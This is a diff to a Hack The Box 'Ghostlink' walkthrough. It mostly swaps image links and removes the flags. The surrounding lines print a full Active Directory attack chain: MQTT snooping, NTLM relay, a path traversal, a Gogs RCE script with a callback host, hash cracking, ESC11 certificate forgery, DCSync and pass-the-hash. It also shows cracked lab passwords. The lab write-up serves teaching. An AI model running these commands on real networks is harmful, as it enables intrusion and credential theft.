@@ -17,11 +17,11 @@ tags:
   - "ADCS"
   - "ESC11"
 excerpt: "A Hard Windows Active Directory box: leak internal hosts over anonymous MQTT, coerce a service account over a health-check, relay it to a file-share, abuse a double URL-encoded path traversal to steal a KeePass vault, land a Gogs symlink RCE (CVE-2025-8110), then abuse ESC11 to forge a Domain Controller certificate."
-readTime: "28 min"
 retired: true
 rating: 4.7
 hasAutoScript: true
 url: "https://asbawy.com/writeups/htb-ghostlink"
+description: "Hack The Box Ghostlink, step by step: MQTT leaks, NTLM relay, a stolen KeePass vault, a Gogs exploit and ESC11 end with a domain controller certificate."
 ---
 
 import { Callout } from "@/components/Callout";
@@ -124,7 +124,7 @@ The MQTT broker on `1883` allows anonymous access. We subscribe to every topic a
 mosquitto_sub -h 10.129.62.59 -p 1883 -t '#' -v -W 8
 ```
 
-![MQTT topic dump](https://i.imgur.com/EQqJ3Mo.png)
+![MQTT topic dump](/images/htb-ghostlink/EQqJ3Mo.webp)
 
 The broker is acting as a **node-tracking / health-monitoring bus** for the group's infrastructure. The interesting topics are:
 
@@ -157,7 +157,7 @@ curl -s -i http://gpz-op26-toolkits.ghostlink.htb/ | grep -i 'gogs\|title'
 - `gpz-op26-secure` → **401**, requires NTLM authentication.
 - `gpz-op26-toolkits` → a **Gogs** instance (self-hosted Git service), anonymously reachable.
 
-![Gogs login page](https://i.imgur.com/jO30WXU.png)
+![Gogs login page](/images/htb-ghostlink/jO30WXU.webp)
 
 <Callout type="info">
   **Fingerprinting Gogs without a version string.** Gogs doesn't advertise its version in the page footer. But it does load its static assets with a *git commit hash* as a cache-buster: `gogs.js?v=5084b4a9b77a506f5e287e82e945e1c6882b827a`. Searching that hash maps it to **Gogs 0.13.3** - which is vulnerable to the authenticated RCE **CVE-2025-8110** (we'll come back to this).
@@ -181,7 +181,7 @@ We run Responder in parallel to see what comes back:
 responder -I tun0 -v
 ```
 
-![Responder captures svc_canary](https://i.imgur.com/Y4V5TQI.png)
+![Responder captures svc_canary](/images/htb-ghostlink/Y4V5TQI.webp)
 
 Within a minute, the worker fetches our URL and hands us an NTLMv2 hash:
 
@@ -205,7 +205,7 @@ We point `ntlmrelayx` at `http://gpz-op26-secure.ghostlink.htb`, republish the M
 ntlmrelayx.py -t http://gpz-op26-secure.ghostlink.htb --http-port 8888 --keep-relaying -socks
 ```
 
-![NTLM relay succeeds](https://i.imgur.com/odde6a1.png)
+![NTLM relay succeeds](/images/htb-ghostlink/odde6a1.webp)
 
 ```text
 [*] (HTTP): Authenticating connection from GHOSTLINK/SVC_CANARY@10.129.62.59 against http://gpz-op26-secure.ghostlink.htb SUCCEED [1]
@@ -214,7 +214,7 @@ ntlmrelayx.py -t http://gpz-op26-secure.ghostlink.htb --http-port 8888 --keep-re
 
 We're now authenticated to the file-share app as `svc_canary`.
 
-![Secureshare app as svc_canary](https://i.imgur.com/A5KXedY.png)
+![Secureshare app as svc_canary](/images/htb-ghostlink/A5KXedY.webp)
 
 The app is a Blazor/ASP.NET front-end with an upload endpoint (`/api/upload`) and a download endpoint (`/api/download/<file>`), as revealed by `app.js`.
 
@@ -266,7 +266,7 @@ curl 'http://127.0.0.1:18080/api/download/%2e%2e%5c%2e%2e%5cwindows%5cwin.ini'
 python3 autosolve/Ghostlink_scripts/traversal_fetch.py '..\..\..\..\..\..\..\windows\win.ini'
 ```
 
-![Path traversal reads win.ini](https://i.imgur.com/4C2nIYF.png)
+![Path traversal reads win.ini](/images/htb-ghostlink/4C2nIYF.webp)
 
 ```text
 [+] ..\..\..\..\..\..\..\windows\win.ini -> HTTP 200, 92 bytes
@@ -314,7 +314,7 @@ We inspect the hive's *recently opened documents* using our forensics inspector:
 python3 autosolve/Ghostlink_scripts/hive_inspect.py loot/ntuser.dat
 ```
 
-![RecentDocs reveals db.zip](https://i.imgur.com/JECFEnP.png)
+![RecentDocs reveals db.zip](/images/htb-ghostlink/JECFEnP.webp)
 
 ```text
 KEY: Software\Microsoft\Windows\CurrentVersion\Explorer\RecentDocs\.zip
@@ -348,7 +348,7 @@ for e in kp.entries:
     print(e.title, '->', e.username, repr(e.password))
 ```
 
-![KeePass entries](https://i.imgur.com/VTROF4P.png)
+![KeePass entries](/images/htb-ghostlink/VTROF4P.webp)
 
 ```text
 Vesper Roth  -> vroth    'mOo03jpsqx8JQYMBwvFP'
@@ -387,7 +387,7 @@ So the attack is:
 python3 autosolve/Ghostlink_scripts/gogs_symlink_rce.py -u http://gpz-op26-toolkits.ghostlink.htb -U vroth -P 'mOo03jpsqx8JQYMBwvFP' -H 10.10.15.187 -p 9002
 ```
 
-![Gogs symlink RCE](https://i.imgur.com/NbANVkc.png)
+![Gogs symlink RCE](/images/htb-ghostlink/NbANVkc.webp)
 
 ```text
 [*] logged in as vroth
@@ -447,7 +447,7 @@ grep -E '^.{20,}$' /usr/share/wordlists/rockyou.txt > trimmed.txt
 hashcat -a 0 -m 10900 nvirelli.hash trimmed.txt -O
 ```
 
-![Hash cracked, user flag](https://i.imgur.com/KDmXrOS.png)
+![Hash cracked, user flag](/images/htb-ghostlink/KDmXrOS.webp)
 
 ```text
 sha256:10000:...:u47YUclrDiwWxBheaSzI
@@ -462,7 +462,7 @@ su nvirelli          # password: u47YUclrDiwWxBheaSzI
 cat /home/nvirelli/user.txt
 ```
 
-<SpoilerFlag label="Ghostlink - User Flag" flag="946398f6fc6e3e70828c7b9fc29cb1dc" />
+<SpoilerFlag label="Ghostlink - User Flag" />
 
 ---
 
@@ -474,7 +474,7 @@ cat /home/nvirelli/user.txt
 proxychains4 -q certipy find -u 'nvirelli@ghostlink.htb' -p 'u47YUclrDiwWxBheaSzI' -dc-ip 10.129.62.59 -vulnerable -stdout
 ```
 
-![certipy finds ESC11](https://i.imgur.com/ds1EEc4.png)
+![certipy finds ESC11](/images/htb-ghostlink/ds1EEc4.webp)
 
 ```text
 CA Name                             : ghostlink-GPZ-OP26-SECURE-CA
@@ -501,7 +501,7 @@ ntlmrelayx.py -t rpc://172.16.20.10 -rpc-mode ICPR -icpr-ca-name 'ghostlink-GPZ-
 coercer coerce -l 10.10.15.187 -t dc01.ghostlink.htb -d ghostlink.htb -u nvirelli -p 'u47YUclrDiwWxBheaSzI' --dc-ip 10.129.62.59 --always-continue
 ```
 
-![ESC11 relay mints a DC cert](https://i.imgur.com/PQYiZwE.png)
+![ESC11 relay mints a DC cert](/images/htb-ghostlink/PQYiZwE.webp)
 
 ```text
 [*] (RPC): Authenticating connection from GHOSTLINK/DC01$@10.129.62.59 against rpc://172.16.20.10 SUCCEED [1]
@@ -519,7 +519,7 @@ certipy auth -pfx DC01.pfx -dc-ip 10.129.62.59 -domain ghostlink.htb
 secretsdump.py 'ghostlink.htb/dc01$@10.129.62.59' -hashes :95763b737d472b93645c595b2322089d -just-dc-user administrator
 ```
 
-![DCSync dumps the Administrator hash](https://i.imgur.com/Fk6cFJv.png)
+![DCSync dumps the Administrator hash](/images/htb-ghostlink/Fk6cFJv.webp)
 
 ```text
 [*] Using the DRSUAPI method to get NTDS.DIT secrets
@@ -532,15 +532,15 @@ Finally, we pass the Administrator hash into WinRM and read the root flag:
 crackmapexec winrm 10.129.62.59 -u administrator -H 8190e067f478002ddd63eb209b016696 -x 'type C:\Users\Administrator\Desktop\root.txt'
 ```
 
-![Root flag](https://i.imgur.com/63OPzYt.png)
+![Root flag](/images/htb-ghostlink/63OPzYt.webp)
 
 ```text
 WINRM  10.129.62.59  5985  DC01  [+] ghostlink.htb\administrator:8190e067f478002ddd63eb209b016696 (Pwn3d!)
 WINRM  10.129.62.59  5985  DC01  [+] Executed command
-WINRM  10.129.62.59  5985  DC01  4f54904aea696f4638d47f38e76927b2
+WINRM  10.129.62.59  5985  DC01  [hidden]
 ```
 
-<SpoilerFlag label="Ghostlink - Root Flag" flag="4f54904aea696f4638d47f38e76927b2" />
+<SpoilerFlag label="Ghostlink - Root Flag" />
 
 ---
 
